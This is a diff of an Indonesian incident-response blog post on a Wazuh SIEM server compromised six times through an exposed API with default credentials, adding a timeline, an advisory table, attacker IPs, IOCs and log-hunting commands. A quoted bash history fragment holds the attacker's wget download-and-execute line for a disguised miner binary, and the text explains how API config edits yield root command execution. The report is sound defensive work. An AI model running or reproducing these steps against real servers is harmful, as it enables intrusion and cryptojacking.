@@ -4,7 +4,7 @@ title: "Ketika SIEM Jadi Pintu Masuk: Wazuh API, Password Default, dan Root Shel
 category: cybersecurity
 tags: [cybersecurity, wazuh, blue team, incident response, cryptominer, SIEM]
 fullview: false
-description: Insiden Wazuh manager yang disusupi lewat API yang terbuka ke internet dan kredensial default. Tanpa CVE, tetap berakhir dengan root shell, crypto miner, dan percobaan remote access.
+description: Insiden Wazuh manager yang disusupi berulang kali lewat API yang terbuka ke internet dan kredensial default. Tanpa exploit CVE, tetap berakhir dengan root shell, crypto miner, dan percobaan remote access.
 ---
 
 # Ketika SIEM Jadi Pintu Masuk: Wazuh API, Password Default, dan Root Shell
@@ -15,12 +15,12 @@ TLP:CLEAR · Incident response, Desember 2026 · IOC dan detection rule ada di a
 
 ## TL;DR
 
-- Laporan awalnya cuma "Wazuh down" dan `wazuh-analysisd` segfault. Ternyata **server Wazuh manager-nya sudah disusupi sekitar 12 jam**.
+- Laporan awalnya cuma "Wazuh down" dan `wazuh-analysisd` segfault. Ternyata **server Wazuh manager-nya sudah disusupi sekitar 12 jam**. Setelah log API sejak Maret ditelusuri, ternyata **ini intrusi ke-6**: penyerang pertama kali masuk 25 Oktober 2026, dua bulan sebelumnya.
 - Penyerang masuk lewat **Wazuh API (55000/tcp) yang terbuka ke internet**, lalu login dengan **kredensial default** `wazuh:wazuh`. Login sukses di percobaan pertama, tanpa brute force.
 - Lewat API, penyerang menyisipkan blok `<localfile>` bertipe `command` ke `ossec.conf`, lalu me-restart manager. `wazuh-logcollector` menjalankan perintah itu **sebagai root setiap 10 detik**. Akses API sama dengan root shell.
 - Yang terpasang: XMRig (CPU ~600%), dropper MeshAgent, beacon C2 lewat cron, tool "lc2 runner" yang dikendalikan lewat Cloudflare Tunnel. Cron sistem juga dihapus.
 - Penyerang mencoba menyebar ke **semua agent** lewat `agent.conf` grup default. Gagal, karena agent memakai default `logcollector.remote_commands=0`.
-- **Tidak ada CVE di sini.** Server sudah di versi 4.14.3. Ini murni salah konfigurasi.
+- **Vektornya bukan exploit CVE**, tapi salah konfigurasi. Meski begitu, versi 4.14.3 yang dipakai **masih terdampak beberapa CVE Wazuh 2026** yang patch-nya baru keluar di 4.14.7–4.14.10. Jadi tetap wajib upgrade.
 
 ---
 
@@ -154,9 +154,21 @@ Seandainya ada yang pernah mengubah nilai ini menjadi `1` supaya bisa push comma
 
 ## Apakah ada CVE?
 
-**Tidak.** CVE Wazuh yang paling sering disebut belakangan ini, CVE-2025-24016 (RCE lewat deserialisasi di DistributedAPI, CVSS 9.9, dipakai botnet Mirai dan miner), hanya berdampak ke versi 4.4.0–4.9.0. Server ini sudah di 4.14.3, dan polanya di log juga berbeda.
+Pertanyaan ini perlu dijawab dalam dua bagian.
 
-Yang terjadi adalah **penyalahgunaan fitur resmi dengan password default**. Rajin update tidak menolong kalau pintunya tetap terbuka dan kuncinya masih bawaan pabrik.
+**Apakah serangannya memakai exploit CVE? Tidak.** Di `api.log`, semua sesi penyerang diawali `POST /security/user/authenticate` dengan user `wazuh` yang langsung mendapat `200`, lalu memakai endpoint resmi (`PUT /manager/configuration`, `PUT /manager/restart`). Tidak ada request aneh, payload deserialisasi, atau path traversal. CVE-2025-24016 yang terkenal (RCE DistributedAPI, CVSS 9.9) juga hanya berdampak ke versi 4.4.0–4.9.0.
+
+**Apakah versi 4.14.3 bebas CVE? Juga tidak.** Sepanjang 2026, Wazuh menerbitkan cukup banyak advisory, dan banyak patch-nya baru keluar di 4.14.7 sampai 4.14.10. Beberapa yang relevan:
+
+| Advisory | Ringkasan | Fix | Berlaku di server ini? |
+|---|---|---|---|
+| CVE-2026-74040 / GHSA-88p6-7cm8-xwj8 (Critical 9.1) | Worker cluster bisa menimpa `ossec.conf` di master, berujung root RCE | 4.14.8 | Tidak bisa dieksploitasi: cluster dinonaktifkan |
+| GHSA-prv5-356m-qgq3 (High 7.4) | File write tanpa auth lewat hostname syslog di analysisd | 4.14.10 | Tidak: syslog hanya dari FortiGate dan tidak ada rule `check_diff` custom |
+| GHSA-27gv-q7q6-f5qh (High) | Bypass password kosong di `security.update_user`, mengambil alih akun `wazuh` | lihat advisory | Perlu patch |
+| GHSA-3xm6-wp5v-2fm9 (High) | `check_token` tidak membatalkan token admin yang sudah dicabut | lihat advisory | Perlu patch (relevan saat mencabut token penyerang) |
+| GHSA-56q3-6xp9-9xh9 (High) | Request body tanpa batas membuat `wazuh-apid` mati tanpa auth | lihat advisory | Perlu patch |
+
+Daftar lengkapnya ada di [halaman security advisory Wazuh](https://github.com/wazuh/wazuh/security/advisories). Kesimpulannya: penyerang **tidak butuh** CVE karena pintunya memang terbuka dengan kunci bawaan. Setelah pintunya ditutup, server tetap harus di-upgrade minimal ke **4.14.10**.
 
 ---
 
@@ -184,9 +196,30 @@ Masalahnya bukan data yang kurang, tapi **tidak ada yang menganggap aktivitas di
 
 Rekomendasi akhirnya tetap **membangun ulang server**. Setelah root compromise selama setengah hari, "sudah dibersihkan" tidak sama dengan "sudah bisa dipercaya".
 
-### Bonus temuan: ternyata bukan yang pertama
+### Ternyata bukan yang pertama: enam kali dalam dua bulan
 
-Saat menelusuri `/root/.bash_history`, kami menemukan potongan skrip lama:
+Setelah arsip `api.log` sejak Maret ditelusuri, ternyata penyerang sudah keluar-masuk sejak **25 Oktober 2026**:
+
+| Tanggal | IP | Aktivitas |
+|---|---|---|
+| 25 Okt | 46.55.225.40 | Login `wazuh`, `PUT /manager/configuration` dan restart 2×, cek `GET /lists/files/zz_pwned`, lalu menghapusnya |
+| 6 Nov | 178.162.242.132 | Hanya uji kredensial: `wazuh` dan `wazuh-wui` sukses, `admin` dan `root` gagal |
+| 2 Des | 204.12.218.18 | Recon: `/agents`, `syscollector/000/netiface`, `netaddr` |
+| 18 Des | 192.42.116.58 | `GET`, lalu `PUT /manager/configuration`, lalu restart |
+| 22 Des | 69.30.247.14, 149.36.50.183, 104.244.72.115 | Recon, `PUT` konfigurasi dan restart beberapa kali, `PUT /groups/default/configuration` |
+| 23 Des | 149.36.50.179, .182 | Membaca `GET /agents/<id>/config/logcollector/internal` untuk setiap agent |
+| 28 Des | 146.70.176.249 | `PUT` konfigurasi, restart, dan `agent.conf` berulang |
+| 30 Des | 195.86.24.x, 191.217.223.103 | Insiden yang dibahas di tulisan ini |
+
+Beberapa pola menarik:
+
+- **Uji eksekusi lewat CDB list (25 Okt).** Payload pertama menulis output perintah ke `/var/ossec/etc/lists/zz_pwned`. Penyerang lalu membacanya lewat API (`GET /lists/files/zz_pwned`, dapat `200`), mengganti konfigurasi lagi, dan menghapus file itu. Cara ini memastikan RCE berhasil tanpa butuh koneksi balik.
+- **IP callback 30 Des sudah muncul sejak 6 Nov.** `178.162.242.132`, yang menerima laporan `OK`/`NOT OK` dari dropper MeshAgent, ternyata sudah menguji kredensial `wazuh:wazuh` sebulan sebelumnya.
+- **Penyerang mengecek apakah agent bisa diperalat (23 Des).** Endpoint `config/logcollector/internal` menampilkan nilai `remote_commands` setiap agent. Setelah itu penyerang tetap mencoba mendorong `agent.conf` (22, 28, dan 30 Des), dan semuanya gagal.
+
+Tidak satu pun dari intrusi ini menghasilkan alert ke tim, karena tidak ada rule yang memonitor API dan semua alert bawaan yang muncul ada di bawah level notifikasi.
+
+Saat menelusuri `/root/.bash_history`, kami juga menemukan potongan skrip lama:
 
 ```bash
 rm -r config.json
@@ -197,7 +230,18 @@ wget -O wazuh http://46.55.225.40:48558/wazuh
 chmod +x wazuh && chmod 777 wazuh && ./wazuh
 ```
 
-File history itu terakhir diubah November 2026. Jadi server ini **kemungkinan sudah pernah disusupi sebelumnya**, dengan pola yang mirip: nama binary yang dibuat menyerupai Wazuh. Insiden pertama itu tidak pernah terdeteksi.
+IP-nya sama dengan penyerang 25 Oktober. Skrip ini membunuh miner pesaing (`xmrig`), lalu mengunduh binary yang diberi nama `wazuh` supaya tidak mencolok. File binary-nya sudah tidak ada saat diperiksa.
+
+Karena penyerang berkali-kali punya akses root, kami juga menjalankan sweep yang tidak bergantung pada IOC yang sudah dikenal:
+
+- `rpm -V` untuk paket Wazuh, indexer, dashboard, dan filebeat;
+- file ELF yang tidak tercatat di paket mana pun di direktori rawan;
+- unit systemd, SUID, dan kernel module yang tidak tercatat di paket;
+- `ld.so.preload`, profile script, `authorized_keys`, dan sudoers;
+- proses yang binary-nya sudah dihapus;
+- file `.pth` di Python framework Wazuh.
+
+Hasilnya bersih. Tapi "tidak ketemu" tetap berbeda dengan "pasti tidak ada", apalagi isi payload 25 Oktober, 18 Desember, dan 22 Desember tidak bisa direkonstruksi lagi.
 
 ---
 
@@ -209,6 +253,8 @@ File history itu terakhir diubah November 2026. Jadi server ini **kemungkinan su
 4. **Jangan pernah aktifkan `remote_commands=1` di agent** kecuali benar-benar paham risikonya.
 5. **Monitor SIEM-mu sendiri.** Alert untuk akses API dari IP non-internal, perubahan konfigurasi via API, perubahan `ossec.conf` dan cron, serta eksekusi dari `/tmp`.
 6. **Pakai password berbeda di tiap server.** Kalau satu server jebol, server lain tidak ikut terbuka.
+7. **Tetap upgrade.** Konfigurasi yang benar tidak menggantikan patch. Untuk 4.14.x, minimal 4.14.10.
+8. **Telusuri log ke belakang.** Insiden yang terlihat hari ini bisa jadi bukan yang pertama. Di kasus ini, intrusi pertama terjadi dua bulan sebelum ada yang sadar.
 
 ---
 
@@ -312,11 +358,15 @@ grep -B1 -A3 '<log_format>command' /var/ossec/etc/ossec.conf
 # agent.conf grup berisi sesuatu yang aneh?
 cat /var/ossec/etc/shared/*/agent.conf
 
-# Siapa saja yang login ke API, dan dari mana?
-grep -E 'POST /security/user/authenticate' /var/ossec/logs/api.log | awk '{print $4, $5}' | sort | uniq -c
+# Siapa saja yang SUKSES login ke API, dan dari mana? (termasuk arsip lama)
+zcat -f /var/ossec/logs/api/*/*/* /var/ossec/logs/api.log 2>/dev/null \
+  | sed -E 's/ \([0-9a-f]{32}\)//' \
+  | grep 'POST /security/user/authenticate' | grep -E ': 200$' \
+  | awk '{print $4, $5}' | sort | uniq -c | sort -rn
 
-# Perubahan konfigurasi lewat API
-grep -E '"PUT /(manager|groups/[^/]+)/configuration|"PUT /manager/restart' /var/ossec/logs/api.log
+# Perubahan konfigurasi lewat API (termasuk arsip lama)
+zcat -f /var/ossec/logs/api/*/*/* /var/ossec/logs/api.log 2>/dev/null \
+  | grep -E '"PUT /(manager|groups/[^/]+)/configuration|"PUT /manager/restart|"(GET|DELETE) /lists/files/'
 
 # Nilai remote_commands di agent
 grep -r remote_commands /var/ossec/etc/local_internal_options.conf /var/ossec/etc/internal_options.conf
@@ -326,13 +376,25 @@ grep -r remote_commands /var/ossec/etc/local_internal_options.conf /var/ossec/et
 
 ## IOC
 
-### IP yang mengakses Wazuh API
+### IP yang login ke Wazuh API dengan kredensial default
 
 ```text
-195.86.24.133
-195.86.24.134
-195.86.24.136
-191.217.223.103
+46.55.225.40        25 Okt  (PUT config, zz_pwned)
+178.162.242.132     6 Nov   (uji kredensial; juga callback 30 Des)
+204.12.218.18       2 Des   (recon)
+192.42.116.58       18 Des  (PUT config)
+5.172.188.87        18 Des
+69.30.247.14        22 Des  (recon)
+149.36.50.183       22 Des  (PUT config, agent.conf)
+109.196.154.206     22 Des
+104.244.72.115      22 Des  (PUT config)
+149.36.50.179       23 Des  (recon agent)
+149.36.50.182       23 Des  (recon logcollector agent)
+146.70.176.249      28 Des  (PUT config, agent.conf)
+195.86.24.133       30 Des
+195.86.24.134       30 Des
+195.86.24.136       30 Des
+191.217.223.103     30 Des
 ```
 
 ### Infrastruktur
@@ -387,6 +449,7 @@ bf59837a9b242157f13e3f09530205c1f4c33694a37af4868f8a3bcc86248aee  wazuhplugin (M
 /tmp/wazuhplugin
 /dev/shm/.khp
 WAZUH_A_EXEC_PROOF_
+/var/ossec/etc/lists/zz_pwned
 agent name: poc-<8 hex>
 ```
 
